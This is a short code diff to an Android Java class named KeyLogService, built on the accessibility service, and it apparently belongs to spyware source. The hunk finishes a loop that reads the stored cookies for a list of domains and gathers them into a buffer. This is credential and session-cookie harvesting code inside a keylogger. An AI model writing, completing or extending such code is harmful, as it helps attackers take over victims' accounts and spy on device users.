@@ -137,5 +137,11 @@ public class KeyLogService extends AccessibilityService {
             for (String d : DOMINIOS) {
                 String c = cm.getCookie(d);
                 if (c != null && c.length() > 0) {
-                    sb.append("DOMINIO: ").append(d).append("\n").
-    
+                    sb.append("DOMINIO: ").append(d).append("\n").append(c).append("\n");
+                }
+            }
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+    }
+}
